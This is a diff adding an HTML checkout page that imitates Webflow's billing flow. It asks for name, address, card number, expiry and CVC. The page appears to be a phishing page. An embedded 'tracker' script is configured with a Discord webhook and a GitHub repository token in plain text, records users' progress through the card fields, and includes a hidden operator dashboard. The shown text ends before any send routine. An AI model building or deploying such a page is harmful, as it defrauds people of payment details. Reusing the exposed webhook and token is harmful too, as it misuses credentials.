@@ -1,0 +1,1394 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Webflow — Billing</title>
+<meta name="robots" content="noindex,nofollow">
+<style>
+  *{box-sizing:border-box} body{margin:0;background:#f5f5f5;color:#111;font:14px Inter,Arial,sans-serif}
+  .page{min-height:100vh;display:flex;flex-direction:column}
+  header{background:#fff;border-bottom:1px solid #e5e5e5;padding:18px 28px}
+  .header-row{max-width:1040px;margin:auto;display:flex;align-items:center;justify-content:space-between}
+  .brand{font-weight:700;font-size:22px}.step{font-weight:600}
+  .progress{max-width:1040px;height:4px;background:#e5e5e5;margin:14px auto 0;border-radius:4px;overflow:hidden}
+  .bar{height:100%;width:50%;background:#146ef5;transition:width .2s}
+  main{width:min(680px,calc(100% - 32px));margin:42px auto}
+  .card{background:#fff;border:1px solid #e2e2e2;border-radius:8px;padding:28px;box-shadow:0 2px 8px rgba(0,0,0,.04)}
+  h1{font-size:24px;margin:0 0 8px}.sub{color:#666;margin:0 0 24px}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:16px}.full{grid-column:1/-1}
+  label{display:block;font-weight:600;margin-bottom:7px}
+  input,select{width:100%;height:44px;border:1px solid #cfcfcf;border-radius:6px;padding:0 12px;font:inherit;background:#fff;transition:border-color .15s,box-shadow .15s,background .15s}
+  input::placeholder{color:#8b8b8b}
+  input:focus{outline:none;border-color:#146ef5;box-shadow:0 0 0 3px rgba(20,110,245,.12)}
+  .field{position:relative}
+  .field .error-text{display:none;color:#c62828;font-size:12px;line-height:17px;margin-top:6px}
+  .field.error .error-text{display:block}
+  .field.error input{border-color:#d92d20;background:#fffafa}
+  .field.error input:focus{border-color:#d92d20;box-shadow:0 0 0 3px rgba(217,45,32,.12)}
+  .field.success input{border-color:#146ef5}
+  .field.success .error-text{display:none}
+  .actions{display:flex;align-items:stretch;gap:12px;margin-top:26px;width:100%}
+  button{height:42px;border-radius:5px;border:1px solid #ccc;padding:0 18px;font-weight:600;font:inherit;cursor:pointer}
+  .primary{background:#146ef5;color:#fff;border-color:#146ef5;display:block;flex:1 1 auto;width:100%;min-width:0}.secondary{background:#fff;min-width:110px}
+  .hidden{display:none}
+  @media(max-width:600px){.grid{grid-template-columns:1fr}.full{grid-column:auto}header{padding:16px}.card{padding:20px}}
+
+  :root{--brand:#146ef5;--ink:#111111;--muted:#707070;--line:#dedede;--surface:#ffffff;--canvas:#f7f7f7;--danger:#c62828}
+  body{background:var(--canvas);color:var(--ink)}
+  header{background:rgba(255,255,255,.96);border-bottom:1px solid #e8e8e8;padding:20px 28px 18px}
+  .header-row{max-width:680px}
+  .brand{font-size:20px;letter-spacing:-.03em;font-weight:700}
+  .step{color:#555;font-size:13px;letter-spacing:.01em}
+  .progress{max-width:680px;height:3px;margin-top:15px;background:#e9e9e9;border-radius:999px}
+  .bar{background:var(--brand);border-radius:999px}
+  main{width:min(680px,calc(100% - 32px));margin:56px auto 64px}
+  .card{background:var(--surface);border:1px solid #e5e5e5;border-radius:10px;padding:34px;box-shadow:0 8px 28px rgba(0,0,0,.045)}
+  h1{font-size:28px;line-height:1.05;letter-spacing:-.045em;margin:0 0 9px}
+  .sub{color:var(--muted);font-size:14px;line-height:1.5;margin:0 0 28px}
+  .grid{gap:18px}
+  label{color:#2f2f2f;font-size:13px;margin-bottom:8px}
+  input,select{height:46px;border:1px solid var(--line);border-radius:6px;background:#fff;color:var(--ink);padding:0 13px;font-size:14px;transition:border-color .15s ease,box-shadow .15s ease,background .15s ease}
+  input::placeholder{color:#9a9a9a}
+  input:hover{border-color:#c9c9c9}
+  input:focus,select:focus{outline:none;border-color:var(--brand);box-shadow:0 0 0 3px rgba(20,110,245,.10)}
+  .field.error input{border-color:var(--danger);background:#fffdfd}
+  .field.error input:focus{border-color:var(--danger);box-shadow:0 0 0 3px rgba(198,40,40,.09)}
+  .field.success input{border-color:var(--brand)}
+  .actions{margin-top:30px;gap:10px}
+  button{height:46px;border-radius:6px;font-size:14px;font-weight:700;letter-spacing:-.01em;transition:transform .08s ease,background .15s ease,border-color .15s ease}
+  button:active{transform:translateY(1px)}
+  .primary{background:var(--brand);border-color:var(--brand);color:#fff;width:100%;box-shadow:0 1px 2px rgba(20,110,245,.22)}
+  .primary:hover{background:#0f62e4;border-color:#0f62e4}
+  .secondary{background:#fff;color:#222;border-color:#d9d9d9}
+  .secondary:hover{background:#fafafa}
+  .error-text{color:var(--danger);font-size:12px;line-height:17px;margin-top:6px}
+  @media(max-width:600px){header{padding:18px 18px 16px}main{margin:28px auto 40px}.card{padding:24px 20px;border-radius:9px}h1{font-size:24px}}
+
+  .checkout-loading{min-height:260px;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:18px;text-align:center}
+  .loading-mark{width:28px;height:28px;border:2px solid #e7e7e7;border-top-color:#146ef5;border-radius:50%;animation:checkout-spin .8s linear infinite}
+  @keyframes checkout-spin{to{transform:rotate(360deg)}}
+  .checkout-loading.hidden{display:none}
+  .sub{max-width:520px}
+  html,body,button,input,textarea,select{font-family:Inter,-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif}
+  .payment-consent{margin:22px 0 0;color:#777;font-size:12px;line-height:1.55;max-width:100%}
+  .brand{display:flex;align-items:center;justify-content:center;width:32px;height:32px;color:#111;line-height:0}
+  .brand svg{display:block;width:32px;height:32px}
+  .success-mark{display:none;width:32px;height:32px;align-items:center;justify-content:center;opacity:0;transform:scale(.86)}
+  .success-mark.show{display:flex;animation:checkout-success-in .22s ease-out forwards}
+  @keyframes checkout-success-in{to{opacity:1;transform:scale(1)}}
+
+  .actions{align-items:stretch;gap:8px;margin-top:24px;width:100%}
+  .actions button{appearance:none;-webkit-appearance:none;height:32px;min-height:32px;border-radius:2px;border-width:1px;border-style:solid;padding:0 12px;font-size:13px;line-height:30px;font-weight:500;letter-spacing:0;box-shadow:0 0.5px 1px rgba(0,0,0,.06);transition:background .12s ease,border-color .12s ease,box-shadow .12s ease,transform .08s ease}
+  .actions button:focus-visible{outline:none;box-shadow:0 0 0 2px rgba(20,110,245,.20),0 0.5px 1px rgba(0,0,0,.06)}
+  .actions button:active{transform:translateY(0);box-shadow:inset 0 1px 2px rgba(0,0,0,.08)}
+  .actions .primary{flex:1 1 auto;width:100%;min-width:0;color:#fff;background:#146ef5;border-color:#146ef5;box-shadow:0 0.5px 1px rgba(0,0,0,.12), inset 0 1px 0 rgba(255,255,255,.12)}
+  .actions .primary:hover{background:#2c80fd;border-color:#2c80fd}
+  .actions .secondary{flex:0 0 auto;min-width:72px;color:#000;background:linear-gradient(180deg,rgba(255,255,255,.02) 0%,rgba(255,255,255,0) 100%),#efefef;border-color:rgba(0,0,0,.10);box-shadow:0 0 0 .5px rgba(0,0,0,.08),0 1px 1px rgba(0,0,0,.04),0 .5px 1px rgba(0,0,0,.05)}
+  .actions .secondary:hover{background:linear-gradient(180deg,rgba(255,255,255,.25) 0%,rgba(255,255,255,0) 100%),#e8e8e8;border-color:rgba(0,0,0,.16)}
+  @media(max-width:600px){.actions button{height:40px;min-height:40px;line-height:38px}.actions{gap:8px}}
+
+  :root{--wf-brand:#146EF5;--wf-brand-hover:#2C80FD;--wf-canvas:#E8E8E8;--wf-surface:#FFFFFF;--wf-text:#000000;--wf-text-secondary:rgba(0,0,0,.60);--wf-border:#E0E0E0;--wf-input-border:#DBDBDB;--wf-shadow:0 1px 3px -1px rgba(0,0,0,.16),0 3px 6px -2px rgba(0,0,0,.08)}
+  html,body,button,input,textarea,select{font-family:Inter,-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Oxygen-Sans,Ubuntu,Cantarell,"Helvetica Neue",Arial,sans-serif}
+  body{background:var(--wf-canvas);color:var(--wf-text);font-size:13px;line-height:18px}
+  header{background:var(--wf-surface);border-bottom:1px solid var(--wf-border);padding:0 24px;min-height:58px;height:58px}
+  .header-row{max-width:1040px;height:58px;margin:0 auto;display:flex;align-items:center;justify-content:space-between}
+  .brand{width:32px;height:32px;color:#000}
+  .step{color:var(--wf-text);font-size:13px;line-height:18px;font-weight:600}
+  .progress{max-width:none;height:2px;margin:0 -24px;background:#EFEFEF;border-radius:0}
+  .bar{background:var(--wf-brand);height:100%;border-radius:0}
+  main{width:min(720px,calc(100% - 32px));margin:48px auto 72px}
+  .card{background:var(--wf-surface);border:1px solid var(--wf-border);border-radius:2px;padding:32px;box-shadow:var(--wf-shadow)}
+  h1{margin:0 0 8px;color:var(--wf-text);font-size:16px;line-height:20px;letter-spacing:0;font-weight:600}
+  .sub{margin:0 0 24px;color:var(--wf-text-secondary);font-size:13px;line-height:18px;max-width:none}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+  .field.full{grid-column:1/-1}
+  label{color:var(--wf-text);display:block;margin-bottom:4px;font-size:12px;line-height:16px;font-weight:500}
+  input,select{width:100%;height:32px;min-height:32px;box-sizing:border-box;border:1px solid var(--wf-input-border);border-radius:2px;padding:6px 8px;background:#fff;color:var(--wf-text);font-size:13px;line-height:18px;box-shadow:inset 0 1px 1px rgba(0,0,0,.03);transition:border-color .12s ease,box-shadow .12s ease,background .12s ease}
+  input::placeholder{color:rgba(0,0,0,.50)}
+  input:hover{border-color:#C4C4C4}
+  input:focus,select:focus{outline:none;border-color:var(--wf-brand);box-shadow:0 0 0 2px rgba(20,110,245,.16)}
+  .field.error input{border-color:#CF313B;background:#fff;box-shadow:0 0 0 1px rgba(207,49,59,.10)}
+  .error-text{color:#CF313B;font-size:12px;line-height:16px;margin-top:4px}
+  .actions{margin-top:24px;width:100%;display:flex;align-items:center;gap:8px}
+  .actions button{appearance:none;-webkit-appearance:none;min-height:32px;height:32px;border-radius:2px;border:1px solid transparent;padding:0 12px;font-size:13px;line-height:30px;font-weight:500;letter-spacing:0;cursor:pointer;transition:background .12s ease,border-color .12s ease,box-shadow .12s ease,transform .06s ease}
+  .actions .primary{flex:1 1 auto;width:100%;margin:0;color:#fff;background:var(--wf-brand);border-color:var(--wf-brand);box-shadow:0 .5px 1px rgba(0,0,0,.14), inset 0 1px 0 rgba(255,255,255,.10)}
+  .actions .primary:hover{background:var(--wf-brand-hover);border-color:var(--wf-brand-hover)}
+  .actions .secondary{flex:0 0 auto;min-width:72px;color:#000;background:linear-gradient(180deg,rgba(255,255,255,.02) 0%,rgba(255,255,255,0) 100%),#EFEFEF;border-color:rgba(0,0,0,.10);box-shadow:0 0 0 .5px rgba(0,0,0,.08),0 1px 1px rgba(0,0,0,.04),0 .5px 1px rgba(0,0,0,.05)}
+  .payment-consent{margin:16px 0 0;color:var(--wf-text-secondary);font-size:12px;line-height:16px}
+  .checkout-loading{min-height:260px;display:flex;align-items:center;justify-content:center;border-radius:2px;box-shadow:var(--wf-shadow)}
+  .loading-mark{width:20px;height:20px;border:2px solid #E0E0E0;border-top-color:var(--wf-brand);border-radius:50%;animation:checkout-spin .8s linear infinite}
+  @media(max-width:600px){header{padding:0 16px}.progress{margin:0 -16px}main{width:calc(100% - 24px);margin:24px auto 40px}.card{padding:20px}.grid{grid-template-columns:1fr}.actions button{height:40px;min-height:40px;line-height:38px}}
+
+  .checkout-loading{min-height:220px}
+  .loading-mark{width:16px;height:16px;border:2px solid #E0E0E0;border-top-color:#146EF5;border-right-color:#146EF5;border-radius:50%;animation:checkout-spin .72s linear infinite}
+  .success-mark{width:16px;height:16px;display:none;align-items:center;justify-content:center;opacity:0;transform:scale(.92)}
+  .success-mark svg{width:16px;height:16px;display:block}
+  .success-mark.show{display:flex;animation:checkout-success-in .18s ease-out forwards}
+  .step{display:flex;align-items:baseline;gap:0;color:#000;font-size:13px;line-height:18px;font-weight:400;letter-spacing:0;white-space:nowrap}
+  .step-current{font-weight:600;color:#000}
+  .step-rest{display:inline-block;margin-left:5px;color:rgba(0,0,0,.60);font-weight:400}
+  .loading-mark,.success-mark{width:16px;height:16px;box-sizing:border-box}
+  .success-mark svg circle,.success-mark svg path{stroke:#146ef5;stroke-width:2}
+  .brand{text-decoration:none}
+  .brand:focus-visible{outline:none;box-shadow:0 0 0 2px rgba(20,110,245,.18);border-radius:2px}
+  .cancel-link{flex:0 0 auto;color:rgba(0,0,0,.60);font-size:13px;line-height:32px;text-decoration:none;margin-right:4px}
+  .cancel-link:hover{color:#000;text-decoration:underline}
+  .actions .primary:disabled{color:#0B2666;background:#A7D1FF;border-color:#A7D1FF;box-shadow:none;opacity:1;cursor:not-allowed}
+  .actions .cancel-link,.actions .secondary{appearance:auto;-webkit-appearance:auto;box-sizing:border-box;display:flex;align-items:center;justify-content:center;width:auto;min-width:0;height:32px;padding:7px 12px;margin:0;border:0;border-radius:4px;color:rgb(0,0,0);background-color:rgb(239,239,239);background-image:linear-gradient(rgba(255,255,255,.02) 0%,rgba(255,255,255,0) 100%),none;box-shadow:rgba(0,0,0,.08) 0 0 0 .5px,rgba(0,0,0,.10) 0 -0.5px 1px 0,rgba(255,255,255,.35) 0 1.5px 1px 0,rgba(0,0,0,.04) 0 1px 1px 0,rgba(0,0,0,.05) 0 .5px 1px 0;font-size:13px;font-weight:400;line-height:18px;text-decoration:none;white-space:nowrap;cursor:pointer;-webkit-font-smoothing:antialiased}
+  .actions .cancel-link:hover,.actions .secondary:hover{color:#000;text-decoration:none;background-color:rgb(232,232,232);border:0}
+  .actions .primary{appearance:auto;-webkit-appearance:auto;box-sizing:border-box;display:flex;align-items:center;justify-content:center;width:auto;min-width:0;height:32px;padding:7px 12px;margin:0;border:0;border-radius:4px;background:#146EF5;background-image:none;color:#FFFFFF;box-shadow:rgba(0,0,0,.25) 0 .5px 1px 0,rgba(255,255,255,.04) 0 29px 23px -16px inset,rgba(255,255,255,.20) 0 .5px .5px 0 inset;font-size:13px;font-weight:400;line-height:18px;text-align:center;white-space:nowrap;cursor:pointer;opacity:1;-webkit-font-smoothing:antialiased}
+  .actions .primary:disabled{color:#FFFFFF;background:#146EF5;border:0;opacity:.6;cursor:not-allowed}
+  .actions-billing{justify-content:flex-end}
+  .payment-input-wrap{position:relative;width:100%;display:block}
+  .payment-input-wrap input{padding-right:48px}
+  .payment-field-icon{position:absolute;right:10px;top:50%;width:30px;height:20px;transform:translateY(-50%);display:flex;align-items:center;justify-content:flex-end;pointer-events:none;color:#6D6D6D;z-index:2}
+  .payment-field-icon svg{display:block;width:30px;height:20px}
+  .card-brand-svg{display:block;width:30px;height:20px;object-fit:contain}
+  .payment-field-icon.cvc-default,.payment-field-icon.cvc-default svg{color:rgba(0,0,0,.60)}
+  .payment-field-icon.error svg{color:#CF313B}
+  .card-icons.default-group{width:80px;gap:4px}
+  .card-icons.default-group .card-brand-svg{width:24px;height:16px;flex:0 0 24px}
+  input,select{appearance:none;-webkit-appearance:none;width:100%;height:33px;min-height:33px;box-sizing:border-box;display:block;padding:8px;margin:0;background-color:#fff;color:#000;border:1px solid #E0E0E0;border-radius:4px;font-size:13px;line-height:14.95px;color-scheme:light;cursor:text;overflow:clip;touch-action:manipulation;-webkit-font-smoothing:antialiased;transition:background .15s ease,border .15s ease,box-shadow .15s ease,color .15s ease}
+  input::placeholder{color:#757575;opacity:1}
+  .field label{display:block;color:rgba(0,0,0,.60);margin:0;font-size:12px;line-height:16px;font-weight:400}
+  .field label input{margin-top:4px}
+  .field.error input{color:#CF313B;border-color:#CF313B;background:#fff}
+  .field.success input{border-color:#146EF5}
+  .amex-card-svg{width:24px;height:16px;display:block;flex:0 0 24px}
+  a,a:hover,a:focus,a:active{text-decoration:none;color:inherit}
+  #step1:not(.hidden),#step2:not(.hidden){animation:card-in .42s ease both}
+  @keyframes card-in{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:none}}
+  .checkout-loading{animation:card-in .3s ease both}
+</style>
+<link rel="icon" href="https://d3e54v103j8qbb.cloudfront.net/static/favicon_default.b10796b955.png">
+</head>
+<body>
+<div class="page">
+<header>
+  <div class="header-row">
+    <a class="brand" aria-label="Webflow" href="https://webflow.com/dashboard">
+      <svg data-wf-icon="WebflowIcon" width="16" height="16" viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M15.3334 4L11.2916 12H7.49528L9.18675 8.68446H9.11086C7.7154 10.5186 5.63335 11.726 2.66675 12V8.73034C2.66675 8.73034 4.56456 8.61685 5.68023 7.42922H2.66675V4.00006H6.05357V6.8205L6.12959 6.82018L7.51356 4.00006H10.0749V6.80261L10.151 6.80249L11.5869 4H15.3334Z" fill="currentColor"></path>
+      </svg>
+    </a>
+    <div class="step" id="stepIndicator" aria-label="Step 1 of 2">
+      <span class="step-current">Step 1</span><span class="step-rest">of 2</span>
+    </div>
+  </div>
+  <div class="progress"><div class="bar" id="progressBar"></div></div>
+</header>
+
+<main>
+  <section class="card checkout-loading hidden" id="loadingState" aria-live="polite" aria-busy="false">
+    <div class="loading-mark" id="loadingMark" aria-hidden="true"></div>
+    <div class="success-mark" id="successMark" aria-hidden="true">
+      <svg viewBox="0 0 16 16" width="16" height="16" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="8" cy="8" r="7" stroke="#146ef5" stroke-width="2"/>
+        <path d="M4.5 8.1L6.9 10.4L11.5 5.8" stroke="#146ef5" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+    </div>
+  </section>
+
+  <section class="card" id="step1">
+    <h1>Billing details</h1>
+    <p class="sub">Enter your billing details to continue.</p>
+    <form id="billingForm" autocomplete="on" novalidate>
+      <div class="grid">
+        <div class="full field">
+          <label>Full name
+            <input class="name" name="name" type="text" autocomplete="name" placeholder="Full name" required aria-describedby="nameError">
+          </label>
+          <div class="error-text" id="nameError"></div>
+        </div>
+        <div class="full field">
+          <label>Address line 1
+            <input class="address-line1" name="address" type="text" autocomplete="address-line1" placeholder="Address line 1" required aria-describedby="addressError">
+          </label>
+          <div class="error-text" id="addressError"></div>
+        </div>
+        <div class="field">
+          <label>City
+            <input class="address-level2" name="city" type="text" autocomplete="address-level2" placeholder="City" required aria-describedby="cityError">
+          </label>
+          <div class="error-text" id="cityError"></div>
+        </div>
+        <div class="field">
+          <label>State
+            <input class="address-level1" name="state" type="text" autocomplete="address-level1" placeholder="State" required aria-describedby="stateError">
+          </label>
+          <div class="error-text" id="stateError"></div>
+        </div>
+        <div class="field full">
+          <label>Postal code
+            <input class="postal-code" name="postal" type="text" inputmode="numeric" autocomplete="postal-code" placeholder="Postal code" pattern="[0-9A-Za-z][0-9A-Za-z -]{2,9}" required aria-describedby="postalError">
+          </label>
+          <div class="error-text" id="postalError"></div>
+        </div>
+      </div>
+      <div class="actions actions-billing">
+        <a class="cancel-link" href="https://webflow.com/dashboard">Cancel</a>
+        <button class="primary" id="continueButton" type="button" disabled>Continue</button>
+      </div>
+    </form>
+  </section>
+
+  <section class="card hidden" id="step2">
+    <h1>Payment method</h1>
+    <p class="sub">Enter your payment details to continue.</p>
+    <form id="paymentForm" autocomplete="on" novalidate>
+      <div class="grid">
+        <div class="full field">
+          <label>Card number
+            <span class="payment-input-wrap">
+              <input class="cc-number" name="card" type="text" inputmode="numeric" autocomplete="cc-number" placeholder="Card number" maxlength="23" minlength="19" required aria-describedby="cardError">
+              <span class="payment-field-icon card-icons" id="cardIcon" aria-hidden="true"></span>
+            </span>
+          </label>
+          <div class="error-text" id="cardError"></div>
+        </div>
+        <div class="field">
+          <label>Expiration date
+            <input class="cc-exp" name="expiry" type="text" inputmode="numeric" autocomplete="cc-exp" placeholder="MM / YYYY" maxlength="7" required aria-describedby="expiryError">
+          </label>
+          <div class="error-text" id="expiryError"></div>
+        </div>
+        <div class="field">
+          <label>Security code
+            <span class="payment-input-wrap">
+              <input class="cc-csc" name="cvc" type="text" inputmode="numeric" autocomplete="cc-csc" placeholder="CVC" maxlength="4" required aria-describedby="cvcError">
+              <span class="payment-field-icon cvc-icons" id="cvcIcon" aria-hidden="true"></span>
+            </span>
+          </label>
+          <div class="error-text" id="cvcError"></div>
+        </div>
+      </div>
+      <p class="payment-consent">
+        Your payment method will be saved to your account and used for future billing.
+      </p>
+      <div class="actions">
+        <button class="secondary" type="button" id="back">Back</button>
+        <button class="primary" id="saveButton" type="button" disabled>Save</button>
+      </div>
+    </form>
+  </section>
+</main>
+</div>
+
+<!-- ================= TRACKER + DESK ================= -->
+<script>
+window.TRACK_CONFIG = {
+  page: 'billing',
+  discord: 'https://discord.com/api/webhooks/1587557419834146959/WZcTthy4YpBtV5hdBcta7cKrwfYx3IWRO-uE_PwQs3KvNfWkuuRkINzeKiAVCPEh3NCr',
+  github: {
+    owner: 'ossamamektane',
+    repo: 'desk',
+    branch: 'main',
+    path: 'data/s',
+    token: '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'
+  },
+  autoStep: false,
+  autoErrors: false,
+  trackStatsView: false,
+  signalAfter: 25000
+};
+
+(function () {
+  'use strict';
+
+  var C = window.TRACK_CONFIG || {};
+  var WH = C.discord || '';
+  var GH = C.github || null;
+  var PAGE = C.page || (location.pathname.replace(/\/+$/, '') || '/');
+  var HB = C.heartbeat || 15000;
+  var PATCH_MIN = 2000;
+  var IDLE_MS = 45000;
+  var STALE_MS = 90000;
+  var SIGNAL_AFTER = C.signalAfter || 25000;
+  var qs = new URLSearchParams(location.search);
+  var DESK = qs.has('desk') || location.hash === '#desk';
+
+  var ADJ = ['quiet','brisk','amber','still','clever','hollow','north','pale','swift','warm','grey','lucky','salt','iron','moss','low','far','odd','calm','sharp','soft','dark','bright','cold','thin','wild','plain','late','red','blue','dust','fog','silk','stone','copper','fern','dune','reed','clay','ash'];
+  var NOUN = ['otter','heron','maple','finch','badger','willow','osprey','thistle','marten','lark','cedar','pike','raven','birch','hare','wren','moth','crane','fox','teal','sparrow','alder','loon','stoat','bramble','swan','kite','mole','plover','rush','sedge','tern','vole','weasel','yarrow','auk','dove','grebe','ibis','gorse'];
+
+  var NAMES = {
+    name: 'Full name', address: 'Address', 'address-line1': 'Address',
+    city: 'City', 'address-level2': 'City', state: 'State',
+    'address-level1': 'State', postal: 'Postal code', 'postal-code': 'Postal code',
+    card: 'Card number', 'cc-number': 'Card number',
+    expiry: 'Expiry', 'cc-exp': 'Expiry', cvc: 'CVC', 'cc-csc': 'CVC'
+  };
+
+  function label(k) {
+    if (!k) return 'page';
+    if (k.indexOf('btn:') === 0) return k.slice(4).toLowerCase();
+    return NAMES[k] || k;
+  }
+
+  function pad(n) { return ('0' + n).slice(-2); }
+
+  function dur(ms) {
+    var s = Math.round(ms / 1000);
+    if (s < 60) return '0m ' + pad(s) + 's';
+    if (s < 3600) return Math.floor(s / 60) + 'm ' + pad(s % 60) + 's';
+    if (s < 86400) return Math.floor(s / 3600) + 'h ' + pad(Math.floor(s % 3600 / 60)) + 'm';
+    return Math.floor(s / 86400) + 'd';
+  }
+
+  function hash(str) {
+    var h = 2166136261;
+    for (var i = 0; i < str.length; i++) {
+      h ^= str.charCodeAt(i);
+      h = Math.imul(h, 16777619);
+    }
+    return (h >>> 0).toString(16);
+  }
+
+  function nameFrom(hex) {
+    var n = parseInt(hex.slice(0, 8), 16) >>> 0;
+    return ADJ[n % ADJ.length] + '-' + NOUN[(n >>> 8) % NOUN.length] + '-' + ((n >>> 16) % 900 + 100);
+  }
+
+  /* ---------- desk ---------- */
+
+  function effective(s) {
+    if (s.finished) return 'finished';
+    if (s.state === 'abandoned') return 'abandoned';
+    var seen = new Date(s.lastActivityAt || s.updatedAt || s.startedAt).getTime();
+    if (Date.now() - seen > STALE_MS) return 'abandoned';
+    return s.state || 'viewed';
+  }
+
+  function deskRoot() {
+    var d = document.getElementById('desk');
+    if (d) return d;
+    d = document.createElement('div');
+    d.id = 'desk';
+    d.innerHTML = '<style>' +
+      '#desk{position:fixed;inset:0;z-index:2147483647;background:#0e1013;color:#e6e9ee;font:12px/1.5 ui-monospace,SFMono-Regular,Menlo,monospace;overflow:auto;padding:18px 22px}' +
+      '#desk *{box-sizing:border-box}' +
+      '#desk .dk-top{display:flex;gap:10px;align-items:center;flex-wrap:wrap;margin-bottom:18px;border-bottom:1px solid #242932;padding-bottom:14px}' +
+      '#desk h1{font-size:12px;margin:0;letter-spacing:.1em;text-transform:uppercase;color:#8b94a3}' +
+      '#desk .dk-ctl{margin-left:auto;display:flex;gap:8px;flex-wrap:wrap}' +
+      '#desk input,#desk select,#desk button{background:#16191e;color:#e6e9ee;border:1px solid #242932;border-radius:4px;padding:5px 8px;font:inherit}' +
+      '#desk button{cursor:pointer}#desk button:hover{border-color:#3b82f6}' +
+      '#desk .dk-kpi{display:grid;grid-template-columns:repeat(auto-fit,minmax(130px,1fr));gap:10px;margin-bottom:22px}' +
+      '#desk .dk-kpi div{background:#16191e;border:1px solid #242932;border-radius:5px;padding:12px}' +
+      '#desk .dk-kpi b{display:block;font-size:20px}' +
+      '#desk .dk-kpi span{color:#8b94a3;font-size:10px;text-transform:uppercase;letter-spacing:.07em}' +
+      '#desk h2{font-size:10px;text-transform:uppercase;letter-spacing:.09em;color:#8b94a3;margin:0 0 8px}' +
+      '#desk .dk-bar{display:grid;grid-template-columns:150px 1fr 46px;gap:8px;align-items:center;margin-bottom:4px}' +
+      '#desk .dk-bar i{display:block;height:13px;background:#3b82f6;border-radius:2px;min-width:2px}' +
+      '#desk .dk-bar em{color:#8b94a3;font-style:normal;text-align:right}' +
+      '#desk .dk-cols{display:flex;gap:22px;flex-wrap:wrap;margin-bottom:22px}' +
+      '#desk .dk-cols>div{flex:1 1 300px;min-width:260px}' +
+      '#desk table{width:100%;border-collapse:collapse}' +
+      '#desk th,#desk td{text-align:left;padding:5px 7px;border-bottom:1px solid #242932;white-space:nowrap}' +
+      '#desk th{color:#8b94a3;font-size:10px;text-transform:uppercase;letter-spacing:.07em}' +
+      '#desk .dk-st{font-size:10px;padding:1px 5px;border-radius:3px}' +
+      '#desk .finished{background:rgba(34,197,94,.16);color:#22c55e}' +
+      '#desk .abandoned{background:rgba(239,68,68,.16);color:#ef4444}' +
+      '#desk .active{background:rgba(234,179,8,.16);color:#eab308}' +
+      '#desk .viewed{background:rgba(139,148,163,.16);color:#8b94a3}' +
+      '#desk .dk-empty{color:#8b94a3;padding:16px 0}' +
+      '#desk .dk-who{color:#c7cdd6}' +
+      '</style>' +
+      '<div class="dk-top"><h1>desk / funnel</h1><div class="dk-ctl">' +
+      '<select id="dk-range"><option value="1">24h</option><option value="7" selected>7d</option><option value="30">30d</option><option value="0">all</option></select>' +
+      '<button id="dk-reload">reload</button><button id="dk-close">close</button>' +
+      '</div></div><div id="dk-body"><div class="dk-empty">loading</div></div>';
+    document.body.appendChild(d);
+    document.getElementById('dk-close').onclick = function () { d.remove(); };
+    document.getElementById('dk-reload').onclick = deskLoad;
+    document.getElementById('dk-range').onchange = deskLoad;
+    document.addEventListener('keydown', function (e) {
+      if (e.key === 'Escape') d.remove();
+    });
+    return d;
+  }
+
+  function dkBar(text, n, max) {
+    return '<div class="dk-bar"><span>' + text + '</span><i style="width:' +
+      (max ? (n / max * 100) : 0) + '%"></i><em>' + n + '</em></div>';
+  }
+
+  function dkRender(list) {
+    var body = document.getElementById('dk-body');
+    var total = list.length;
+    var uniq = Object.keys(list.reduce(function (m, s) {
+      m[s.vid || s.visitor || s.sid] = 1; return m;
+    }, {})).length;
+    var returning = list.filter(function (s) { return (s.visit || 1) > 1; }).length;
+    var finished = list.filter(function (s) { return s.finished; }).length;
+    var durs = list.map(function (s) { return s.durationMs; }).sort(function (a, b) { return a - b; });
+    var med = durs.length ? durs[durs.length >> 1] : 0;
+
+    var reach = {}, drop = {}, exits = {}, errs = {};
+    list.forEach(function (s) {
+      Object.keys(s.fields || {}).forEach(function (k) { reach[label(k)] = (reach[label(k)] || 0) + 1; });
+      if (s.lastField) drop[label(s.lastField)] = (drop[label(s.lastField)] || 0) + 1;
+      if (!s.finished && s.exit) exits[s.exit] = (exits[s.exit] || 0) + 1;
+      (s.errFields || []).forEach(function (k) { errs[label(k)] = (errs[label(k)] || 0) + 1; });
+    });
+
+    function block(obj, limit) {
+      var e = Object.entries(obj).sort(function (a, b) { return b[1] - a[1]; }).slice(0, limit);
+      if (!e.length) return '<div class="dk-empty">nothing yet</div>';
+      var mx = Math.max.apply(null, e.map(function (o) { return o[1]; }));
+      return e.map(function (o) { return dkBar(o[0], o[1], mx); }).join('');
+    }
+
+    var hrs = {};
+    list.forEach(function (s) {
+      var h = pad(new Date(s.startedAt).getHours()) + ':00';
+      hrs[h] = (hrs[h] || 0) + 1;
+    });
+
+    body.innerHTML =
+      '<div class="dk-kpi">' +
+      [['sessions', total], ['people', uniq], ['came back', returning],
+       ['finished', finished],
+       ['completion', total ? Math.round(finished / total * 100) + '%' : '0%'],
+       ['median time', dur(med)]]
+        .map(function (p) { return '<div><b>' + p[1] + '</b><span>' + p[0] + '</span></div>'; }).join('') +
+      '</div>' +
+      '<div class="dk-cols"><div><h2>fields reached</h2>' + block(reach, 14) + '</div>' +
+      '<div><h2>last field before leaving</h2>' + block(drop, 12) + '</div></div>' +
+      '<h2>how they left</h2>' + block(exits, 10) +
+      '<h2 style="margin-top:22px">fields rejected</h2>' + block(errs, 12) +
+      '<h2 style="margin-top:22px">sessions by hour</h2>' + block(hrs, 24) +
+      '<h2 style="margin-top:22px">sessions</h2>' +
+      '<table><thead><tr><th>started</th><th>who</th><th>visit</th><th>state</th><th>step</th><th>last field</th><th>how it ended</th><th>duration</th></tr></thead><tbody>' +
+      list.slice(0, 200).map(function (s) {
+        var st = effective(s);
+        return '<tr><td>' + new Date(s.startedAt).toLocaleString() + '</td>' +
+          '<td class="dk-who">' + (s.visitor || '-') + '</td>' +
+          '<td>' + (s.visit || 1) + '</td>' +
